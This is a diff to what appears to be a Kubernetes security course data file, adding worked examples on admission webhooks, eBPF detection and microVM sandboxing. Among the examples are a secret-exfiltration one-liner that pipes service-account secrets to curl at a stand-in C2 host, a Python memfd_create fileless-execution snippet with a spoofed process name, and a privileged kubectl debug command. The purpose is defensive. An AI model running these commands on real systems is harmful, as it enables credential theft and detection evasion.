         title: "External Cosign Registry Lookups Add Admission Latency",
         detail:
           "Verifying OCI image signatures over the network during every pod admission can time out API requests under registry blips; cache verified digest decisions briefly and size webhook timeouts carefully.",
+        example:
+          "When `ghcr.io` experiences a 6-second spike and Kyverno's webhook `timeoutSeconds: 5` expires, every pod rollout fails until registry signature caching and a 10s timeout are configured.",
       },
       {
         title: "Rego v1 Syntax Changes & CronJob Nested PodSpec Paths",
         detail:
           "OPA v1.0+ and modern Gatekeeper require `import rego.v1` keywords (`if`, `contains`, `in`), breaking older Rego v0 rules on upgrade; similarly, `CronJob` objects nest their pod spec under `spec.jobTemplate.spec.template.spec`, so policies inspecting only `spec.template.spec` silently skip scheduled jobs.",
+        example:
+          "A Rego rule checking only `input.review.object.spec.template.spec` blocks bad `Deployments` yet silently admits a `CronJob` running `alpine:latest` under `spec.jobTemplate.spec.template.spec`.",
       },
     ],
     edgeCases: [
@@ -2009,6 +2337,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "When multiple mutating webhooks (such as a Kyverno registry-mirror mutator, a service-mesh sidecar injector, and Gatekeeper mutations) run in arbitrary order, a sidecar injected *after* a security mutator or validation pass can miss required `securityContext` fields or bypass a digest rewrite.",
         mitigation:
           "Use `reinvocationPolicy: IfNeeded` on mutating webhooks where order matters, validate all final pod containers (including `initContainers` and `ephemeralContainers`) in validating policies, and rely on Pod Security Admission (which executes after all mutating webhooks) as the final baseline backstop.",
+        example:
+          "Istio's mutating webhook runs after Kyverno's security mutator and injects an `istio-init` container without `runAsNonRoot: true`, failing Pod Security Admission unless `reinvocationPolicy: IfNeeded` is set.",
       },
       {
         title: "Webhook failurePolicy: Fail Causing Control-Plane Deadlock",
@@ -2016,6 +2346,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "Setting `failurePolicy: Fail` globally without namespace exclusions can prevent CoreDNS, CNI pods, or the admission webhook's own replacement pods from scheduling after a node outage.",
         mitigation:
           "Always exclude `kube-system` and the policy engine's own namespace via `namespaceSelector`, run >=2 replicas across availability zones, and keep critical structural rules in native in-process CEL `ValidatingAdmissionPolicy`.",
+        example:
+          "After a node reboot, all 2 Gatekeeper pods are evicted; kube-apiserver calls Gatekeeper's `failurePolicy: Fail` webhook to admit the replacement Gatekeeper pod, deadlocking cluster recovery.",
       },
       {
         title: "Ephemeral Debug Containers Bypassing Deployment Checks",
@@ -2023,6 +2355,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "An attacker or operator with `pods/ephemeralcontainers` update access attaches a privileged debug container to an already-running pod, bypassing creation-only Deployment rules.",
         mitigation:
           "Include `UPDATE` operations on `pods/ephemeralcontainers` in validating policies and restrict RBAC permissions for ephemeral containers in production.",
+        example:
+          "An operator with `pods/ephemeralcontainers` RBAC runs `kubectl debug pod/payments-api --profile=sysadmin --image=ubuntu:latest`, gaining privileged access inside a Restricted Deployment.",
       },
     ],
     detection: [
@@ -2030,16 +2364,22 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
         source: "Kubernetes API Server Audit Logs & Policy Engine Metrics",
         signal:
           "Spikes in `gatekeeper_violations` or `kyverno_policy_results_total{rule_result=\"fail\"}`, API audit `403` denials from admission webhooks, or unexpected policy transitions from `deny`/`Enforce` back to `dryrun`/`Audit`.",
+        example:
+          "Prometheus metric `kyverno_policy_results_total{policy=\"require-signed-images\",rule_result=\"fail\"}` increments alongside K8s audit `responseStatus.code: 403, message: \"admission webhook validate.kyverno.svc denied\"`.",
       },
       {
         source: "kube-apiserver Admission Webhook Prometheus Metrics",
         signal:
           "Rising `apiserver_admission_webhook_fail_open_count` (indicating webhook bypasses under failure), `apiserver_admission_webhook_admission_duration_seconds` approaching timeout, or webhook endpoint connection errors.",
+        example:
+          "Alert fires on `increase(apiserver_admission_webhook_fail_open_count{name=\"validation.gatekeeper.sh\"}[5m]) > 0`, showing manifests admitted unvalidated during a webhook outage.",
       },
       {
         source: "Kubernetes Control-Plane RBAC & Webhook Drift Audit",
         signal:
           "Any `delete` or `patch` against `ValidatingWebhookConfiguration`, `MutatingWebhookConfiguration`, `ValidatingAdmissionPolicy`, `ConstraintTemplate`, or Kyverno `ClusterPolicy` performed outside the designated GitOps controller ServiceAccount (ATT&CK T1562).",
+        example:
+          "K8s Audit logs `verb: \"delete\", objectRef.resource: \"validatingwebhookconfigurations\", objectRef.name: \"gatekeeper-validating-webhook-configuration\", user.username: \"ops-temp\"`.",
       },
     ],
     handsOnPractice: {
@@ -2066,6 +2406,12 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
       "Run verifier-safe eBPF programs inside the Linux kernel. Observe system calls, file opens, and sockets with container context. Block zero-days, reverse shells, and container escapes at the moment they happen.",
     mentalModel:
       "Image scans and admission controllers check static files at startup. They see nothing after a running service hits memory corruption, deserialization RCE, or credential theft. eBPF (extended Berkeley Packet Filter) loads sandboxed bytecode into Linux kernel tracepoints, kprobes, and BPF_LSM hooks. It records every execve, openat, and tcp_connect with the exact pod and namespace. An unprivileged container process cannot unhook kernel probes the way it can unhook user-space LD_PRELOAD tools. BPF_LSM can even reject a system call before it finishes.",
+    instantExamples: {
+      small:
+        "A Tetragon `TracingPolicyNamespaced` hooking `security_bprm_check` sends in-kernel `Sigkill` the instant an RCE payload inside `payments/payments-api` invokes `/bin/sh` or reads `/etc/shadow`.",
+      tricky:
+        "Loading an ELF binary into anonymous memory via `memfd_create(\"\")` + `execveat(fd, \"\", ...)` executes fileless code with path `memfd:` that slips past naive `/tmp` or `/bin/sh` filename-only rules.",
+    },
     standards: [
       "MITRE ATT&CK Containers & Linux Matrices",
       "MITRE D3FEND D3-SPP / D3-FA (Process & File Monitoring)",
@@ -2079,6 +2425,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "Before loading eBPF bytecode, the Linux kernel verifier statically proves bounded loops, valid pointer arithmetic, and no kernel memory corruption. Tracepoints/kprobes provide stable observation hooks, while BPF_LSM hooks (Linux 5.7+) permit synchronous allow/deny return codes.",
         keyMechanism:
           "CO-RE (Compile Once - Run Everywhere) uses kernel BTF (/sys/kernel/btf/vmlinux) to relocate struct offsets safely across kernel versions.",
+        example:
+          "The kernel verifier rejects an eBPF program with an unbounded `while` loop at `bpf(BPF_PROG_LOAD)` time, while a verified CO-RE program uses `/sys/kernel/btf/vmlinux` to read `task_struct` offsets across 5.15 and 6.8 kernels.",
       },
       {
         title: "Behavioral Threat Detection with Falco Rules",
@@ -2086,6 +2434,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "Falco consumes kernel syscall events via its modern eBPF driver, enriches them with container/Kubernetes metadata, and fires alerts on behavioral anomalies: interactive shells spawned inside containers, writes beneath /etc or /bin, or unexpected outbound C2 connects.",
         keyMechanism:
           "Streaming syscall filter rules evaluate process lineage (proc.pname, proc.cmdline) and container context in near real time.",
+        example:
+          "A Falco rule matching `spawned_process and container and proc.name in (sh, bash) and proc.pname = \"payments-api\"` alerts within milliseconds when a Go binary forks an interactive shell.",
       },
       {
         title: "Synchronous In-Kernel Blocking with Cilium Tetragon",
@@ -2093,6 +2443,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "Cilium Tetragon TracingPolicies attach directly to kernel functions and LSM hooks, enabling synchronous enforcement actions (Sigkill, Override return values) directly inside kernel space without waiting for a user-space daemon round trip.",
         keyMechanism:
           "In-kernel map lookups compare syscall arguments against pod selectors and issue bpf_send_signal(SIGKILL) before the malicious binary executes.",
+        example:
+          "When a pod calls `open(\"/etc/shadow\", O_RDONLY)`, Tetragon's `security_file_open` hook runs `bpf_send_signal(SIGKILL)` inside kernel context before `openat` returns a readable file descriptor.",
       },
       {
         title: "Container-Aware Telemetry Enrichment & SIEM Integration",
@@ -2100,6 +2452,8 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
           "Raw host PIDs lose meaning across ephemeral pods; eBPF security agents correlate cgroup IDs and mount namespaces with Kubelet/CRI metadata so every alert carries exact Pod, Namespace, Image Digest, and parent process lineage into SIEMs.",
         keyMechanism:
           "Kernel cgroup_id maps directly to containerd/CRI-O pod metadata caches maintained by the node DaemonSet.",
+        example:
+          "Instead of a bare `pid=29411`, Tetragon resolves `cgroup_id` to `namespace=payments pod=payments-api-7d9f image=ghcr.io/corp/payments-api@sha256:6b2a...` and links parent `payments-api` -> child `/bin/sh`.",
       },
     ],
     practicalExample: {
@@ -2173,16 +2527,22 @@ spec:
         title: "Hooking Broad Tracepoints Without In-Kernel Filtering Overloads Nodes",
         detail:
           "Capturing every `read`/`write` or `openat` syscall across noisy logging/database pods generates gigabytes of events per minute; filter tightly by process, path prefix, or pod namespace inside eBPF maps before emitting to user space.",
+        example:
+          "Attaching an unfiltered `sys_enter_openat` probe on an Elasticsearch node emits 200,000 events/sec to user space, burning 3 CPU cores and dropping security events.",
       },
       {
         title: "User-Space Kill Signals Lose Races Against Fast One-Liner Exploits",
         detail:
           "Relying on a user-space daemon to read an alert and send `SIGKILL` leaves a multi-millisecond race window where a payload can already exfiltrate secrets; use in-kernel Tetragon `Sigkill` or `BPF_LSM` `Override` actions for synchronous blocking.",
+        example:
+          "A user-space Falco response webhook takes 150ms to call `kubectl delete pod`, plenty of time for `/bin/sh -c \"cat /var/run/secrets/... | curl -d @- https://c2.test\"` to complete in 30ms.",
       },
       {
         title: "CONFIG_BPF_LSM=y Without bpf in /sys/kernel/security/lsm Breaks lsmhooks",
         detail:
           "Many Linux distributions compile `CONFIG_BPF_LSM=y` into the kernel yet omit `bpf` from the default `lsm=` boot parameter; Tetragon `lsmhooks` policies fail to attach unless `grep -w bpf /sys/kernel/security/lsm` succeeds (use `kprobes` + `Sigkill` where boot parameters cannot be changed).",
+        example:
+          "`grep CONFIG_BPF_LSM /boot/config-$(uname -r)` shows `=y`, yet `cat /sys/kernel/security/lsm` outputs `lockdown,capability,yama,apparmor` (missing `bpf`), causing Tetragon `lsmhooks` policies to fail to load.",
       },
     ],
     edgeCases: [
@@ -2192,6 +2552,8 @@ spec:
           "During a container fork bomb, massive compilation job, or traffic spike, kernel eBPF hooks produce events faster than the user-space Falco or Tetragon collector drains the shared BPF `ringbuf`, silently dropping critical intrusion events.",
         mitigation:
           "Perform aggressive pre-filtering inside eBPF programs before `bpf_ringbuf_output`, increase ringbuf sizes, alert on Prometheus ringbuf-drop metrics, and enforce critical blocks synchronously in-kernel so prevention does not rely on ringbuf delivery.",
+        example:
+          "An attacker triggers a 500-process `fork` storm inside a compromised pod to overflow the eBPF `ringbuf` and hide a concurrent `curl` exfiltration event from user-space Falco logs.",
       },
       {
         title: "Execve Argument Spoofing or Syscall Obfuscation via memfd_create",
@@ -2199,6 +2561,8 @@ spec:
           "Attackers load an ELF payload into anonymous RAM using `memfd_create()` and execute it via `execveat()` on the file descriptor, bypassing naive filename-only path checks.",
         mitigation:
           "Monitor `memfd_create` and anonymous/unlinked binary execution (`proc.exepath` starting with `memfd:` or deleted paths) and block `memfd_create` via seccomp where unused.",
+        example:
+          "A Python one-liner calls `fd = os.memfd_create('kworker'); os.write(fd, elf_bytes); os.execve(f'/proc/self/fd/{fd}', ['[kworker/0:1]'], {})`, spoofing `argv[0]` as a kernel thread and avoiding disk paths.",
       },
       {
         title: "Kernel BTF / BPF_LSM Missing on Older Managed Node AMIs",
@@ -2206,6 +2570,8 @@ spec:
           "Mixed node pools running older Linux 4.x/5.4 kernels lack `/sys/kernel/btf/vmlinux` or active `bpf` LSM support, causing Tetragon `TracingPolicy` enforcement hooks to fail on those nodes while succeeding elsewhere.",
         mitigation:
           "Enforce node OS baselines (Linux 5.15+/6.x with BTF and `bpf` in `/sys/kernel/security/lsm`) via node-pool health checks and alert on DaemonSet policy load failures at startup.",
+        example:
+          "A cluster upgrade leaves two legacy Amazon Linux 2 (kernel `5.4`) nodes in the pool where `/sys/kernel/btf/vmlinux` is absent, silently leaving pods scheduled on those two nodes unprotected.",
       },
     ],
     detection: [
@@ -2213,16 +2579,22 @@ spec:
         source: "Cilium Tetragon JSON Event Stream (tetra / SIEM)",
         signal:
           "`process_kprobe` or `process_lsm` events carrying `action: \"KPROBE_ACTION_SIGKILL\"` or `\"LSM_ACTION_OVERRIDE\"` with `k8s.namespace`, `k8s.pod_name`, container image digest, binary path, and full parent `process_exec` ancestry.",
+        example:
+          "Tetragon JSON emits `{\"process_kprobe\":{\"process\":{\"pod\":{\"namespace\":\"payments\",\"name\":\"payments-api\"},\"binary\":\"/bin/sh\"},\"function_name\":\"security_bprm_check\",\"action\":\"KPROBE_ACTION_SIGKILL\"}}`.",
       },
       {
         source: "Falco eBPF Driver Alerts (Falcosidekick -> SIEM)",
         signal:
           "High-priority detections for `Terminal shell in container`, `Read sensitive file untrusted`, `Contact K8S API Server From Container`, or `Fileless execution via memfd_create` correlated with container image and pod metadata.",
+        example:
+          "Falco alert: `Critical Fileless execution via memfd_create (pod=payments-api ns=payments proc=python3 exepath=memfd:kworker cmdline=[kworker/0:1])`.",
       },
       {
         source: "eBPF Collector Health & Tamper Telemetry (Prometheus / K8s Audit)",
         signal:
           "Non-zero ringbuf drop counters (`tetragon_ringbuf_errors_total`, `tetragon_ringbuf_lost_total`, or Falco drop counters), `delete`/`patch` on `TracingPolicy`/`TracingPolicyNamespaced` outside GitOps controllers, or Tetragon/Falco DaemonSet pods missing on any `Ready` node.",
+        example:
+          "Prometheus alerts on `rate(tetragon_ringbuf_lost_total[5m]) > 0` or K8s audit records `verb: \"delete\", objectRef.resource: \"tracingpoliciesnamespaced\", objectRef.name: \"block-prod-shells-and-shadow\"`.",
       },
     ],
     handsOnPractice: {
@@ -2249,6 +2621,12 @@ spec:
       "Isolate untrusted, multi-tenant, or AI-generated code beyond shared-kernel Docker containers by intercepting syscalls in a user-space kernel (gVisor) or running dedicated per-workload KVM guest kernels (Firecracker / Kata Containers).",
     mentalModel:
       "Standard OCI containers (`runc`) share one host Linux kernel across every container on a node; namespaces and seccomp shrink the interface, but a single unpatched kernel privilege escalation compromises every co-located tenant. Strong workload sandboxing introduces a second independent kernel boundary: gVisor replaces the host syscall surface with a memory-safe Go user-space kernel (Sentry) constrained to roughly 50-70 tightly filtered host syscalls, while Firecracker and Kata Containers boot a dedicated Linux kernel per pod inside hardware KVM virtualization with stripped-down Rust VMM device emulation.",
+    instantExamples: {
+      small:
+        "Adding `runtimeClassName: gvisor` routes an untrusted Python pod through `runsc`'s Go user-space kernel, so `dmesg` prints gVisor's simulated boot banner and a host `nf_tables` kernel zero-day cannot reach the host Linux kernel.",
+      tricky:
+        "Even inside a KVM Firecracker microVM, an unblocked outbound proxy or missing `NetworkPolicy` lets untrusted AI-generated code hit `http://169.254.169.254` or internal `10.0.0.0/8` services over the network.",
+    },
     standards: [
       "NIST SP 800-190 (Workload Isolation Tiers)",
       "Kubernetes RuntimeClass Specification",
@@ -2262,6 +2640,8 @@ spec:
           "`runc` containers rely on a single 30M-line C kernel for process isolation. Multi-tenant SaaS, untrusted webhooks, CI build runners, and LLM code-execution sandboxes require stronger kernel boundaries to contain zero-day container escapes.",
         keyMechanism:
           "Kubernetes `RuntimeClass` routes sensitive pods to `runsc` (gVisor) or `kata-fc` (Kata/Firecracker) on the same cluster.",
+        example:
+          "Trusted internal microservices stay on `runc` for native speed, while LLM code-runner pods carry `runtimeClassName: gvisor` (or `kata-fc`) so a kernel LPE inside the runner cannot touch co-tenant pods.",
       },
       {
         title: "gVisor Architecture: Sentry, Gofer & Host Syscall Reduction",
@@ -2269,6 +2649,8 @@ spec:
           "gVisor implements the Linux ABI inside a memory-safe Go user-space process (Sentry) that handles ~250+ Linux syscalls itself while its host seccomp filter permits only roughly 50-70 tightly scoped host syscalls (with ~20 on the common hot path, versus 300+ in default `runc`). File operations proxy out-of-band through an isolated Gofer process.",
         keyMechanism:
           "KVM or `systrap` platforms intercept guest syscalls and dispatch them to Sentry instead of the host Linux kernel.",
+        example:
+          "When untrusted Python calls `openat()` and `socket()`, Sentry handles the syscall in Go user space and proxies allowed file I/O through `runsc-gofer`, exposing only ~50-70 filtered host syscalls instead of 300+.",
       },
       {
         title: "Firecracker & Kata MicroVMs: Hardware KVM Isolation",
@@ -2276,6 +2658,8 @@ spec:
           "Firecracker (written in Rust) and Kata Containers boot each pod inside an ultra-lightweight KVM virtual machine (~125ms boot, minimal RAM overhead) with its own guest Linux kernel and no legacy QEMU PCI/BIOS device surface.",
         keyMechanism:
           "Intel VT-x / AMD-V hardware virtualization enforces EPT/NPT guest memory isolation, backed by a jailed single-purpose VMM process.",
+        example:
+          "Kata with Firecracker boots a dedicated Linux guest kernel per pod in ~125ms with ~5 MiB VMM overhead, isolating guest memory via hardware EPT/NPT without legacy QEMU PCI/USB emulators.",
       },
       {
         title: "Combining MicroVMs with Egress Proxies & Resource Quotas",
@@ -2283,6 +2667,8 @@ spec:
           "Even inside a microVM or gVisor sandbox, untrusted workloads can still abuse network egress (SSRF, C2, lateral probes) or exhaust host CPU/disk I/O unless paired with default-deny NetworkPolicies, egress proxies, and strict cgroup limits.",
         keyMechanism:
           "VMM jailer wraps each microVM process in chroot, seccomp, non-root UID, and cgroup CPU/memory caps.",
+        example:
+          "Wrapping each microVM in Firecracker's `jailer` (`chroot` + `seccomp` + UID `65532`) plus an egress Envoy allowlist prevents a rogue script from mining CPU or exfiltrating via raw TCP.",
       },
     ],
     practicalExample: {
@@ -2359,16 +2745,22 @@ spec:
         title: "gVisor Adds Noticeable Syscall and Filesystem I/O Overhead",
         detail:
           "Intercepting high-frequency syscalls and proxying disk writes through Gofer degrades database, heavy build, and high-throughput I/O workloads; reserve gVisor for untrusted parsers, HTTP handlers, and code sandboxes.",
+        example:
+          "Running `npm install` (50,000 small file `stat`/`openat` calls) or PostgreSQL inside `runsc` slows down 3x-8x due to Gofer file-proxy round trips compared to native `runc`.",
       },
       {
         title: "Firecracker and Kata Require KVM Hardware Virtualization",
         detail:
           "Running KVM microVMs in cloud environments requires bare-metal instances (`.metal`) or hypervisors with nested virtualization explicitly enabled; standard virtualized cloud nodes often lack `/dev/kvm`.",
+        example:
+          "Scheduling a `runtimeClassName: kata-fc` pod onto a standard `m6i.xlarge` EC2 node fails with `open /dev/kvm: no such file or directory` because only `.metal` instances expose KVM.",
       },
       {
         title: "Host eBPF Runtime Sensors Cannot Directly Inspect MicroVM Guest Internals",
         detail:
           "Because Firecracker and Kata boot a separate guest Linux kernel inside KVM, host DaemonSets like Falco or Tetragon only observe the host VMM process (`firecracker`/`qemu`), not individual guest processes; pair microVMs with host egress proxy inspection and guest-side or Kata-agent telemetry.",
+        example:
+          "When a script spawns `/bin/sh` inside a Kata microVM, host Tetragon only sees the `firecracker` VMM process running `ioctl(KVM_RUN)` and misses the guest `execve` unless guest-side telemetry or egress inspection is enabled.",
       },
     ],
     edgeCases: [
@@ -2378,6 +2770,8 @@ spec:
           "A customer workload running Docker-in-Docker, eBPF tools, or niche `ioctl` calls fails inside gVisor because Sentry does not implement every obscure Linux kernel subsystem, while Firecracker fails to boot on standard non-KVM cloud VMs.",
         mitigation:
           "Use gVisor on standard cloud VMs for general untrusted apps/parsers/Python sandboxes, and provision bare-metal KVM node pools with Kata/Firecracker for workloads needing full Linux kernel compatibility.",
+        example:
+          "A CI runner pod scheduled on `runtimeClassName: gvisor` crashes with `ENOSYS` when running BuildKit/eBPF tools, whereas moving it to a `.metal` `kata-fc` pool gives full Linux kernel compatibility.",
       },
       {
         title: "Host-Side Escape via Exposed VMM or virtio-fs Host Bind Mounts",
@@ -2385,6 +2779,8 @@ spec:
           "Mounting sensitive host paths via `virtio-fs` into a Kata microVM or using an overly complex QEMU device model re-introduces host-level escape paths even with separate guest kernels.",
         mitigation:
           "Use minimal Rust VMMs (Firecracker or Cloud Hypervisor), run each VMM inside the Firecracker `jailer` (`chroot` + `seccomp` + non-root), and forbid `hostPath` mounts into sandboxed pods.",
+        example:
+          "Mounting `hostPath: /var/run/containerd` into a Kata pod over `virtio-fs` lets guest code talk straight to the host container runtime socket and escape the microVM boundary.",
       },
       {
         title: "Microarchitectural Side Channels Across Co-Resident Sandboxes",
@@ -2392,6 +2788,8 @@ spec:
           "Even isolated KVM microVMs sharing hyperthreaded physical CPU cores can leak sensitive secrets via transient execution or L1/branch-predictor side channels.",
         mitigation:
           "Disable SMT (`nosmt`) or enable Linux Core Scheduling on sensitive multi-tenant bare-metal hosts alongside updated CPU microcode.",
+        example:
+          "Two untrusted tenant microVMs sharing SMT sibling threads on one physical core leak L1 cache/branch-predictor timing unless the bare-metal host boots with `nosmt` or enforces Linux Core Scheduling.",
       },
     ],
     detection: [
@@ -2399,16 +2797,22 @@ spec:
         source: "Kubernetes Admission Controller & API Server Audit Logs",
         signal:
           "Any Pod created in untrusted/sandbox namespaces (`ai-sandbox`, `ci-runners`) missing `spec.runtimeClassName` (`gvisor` or `kata-fc`), requesting `hostPath`/`hostNetwork`, or landing on a node lacking the `sandbox-runtime` label.",
+        example:
+          "K8s Audit logs `verb: \"create\", namespace: \"ai-sandbox\", objectRef.resource: \"pods\"` with `requestObject.spec.runtimeClassName: null`, triggering an immediate admission rejection alert.",
       },
       {
         source: "Host Kernel auditd SECCOMP (type=1326) & Host eBPF Telemetry",
         signal:
           "Unexpected host syscalls or `SCMP_ACT_KILL` denials from `runsc-sandbox`, `runsc-gofer`, or jailed `firecracker` processes, or any VMM process attempting to open host filesystem paths outside its jailer chroot.",
+        example:
+          "Host auditd emits `type=SECCOMP comm=\"runsc-sandbox\" syscall=59 code=0x80000000` (`SCMP_ACT_KILL_PROCESS`) or `comm=\"firecracker\"` attempting `openat(\"/etc/shadow\")` outside `/srv/jailer`.",
       },
       {
         source: "Egress Proxy & CNI NetworkPolicy Logs (Envoy / Cilium Hubble)",
         signal:
           "Outbound connection attempts from sandboxed pods toward `169.254.169.254`, RFC 1918 private networks, the Kubernetes API server, or non-allowlisted external hosts, alongside repeated cgroup `OOMKilled` / CPU-throttling bursts indicating sandbox DoS or escape probing.",
+        example:
+          "Envoy egress log emits `src_pod=ai-sandbox/untrusted-code-runner dst=169.254.169.254:80 action=DENY` paired with Kubernetes event `Warning OOMKilling container=runner`.",
       },
     ],
     handsOnPractice: {
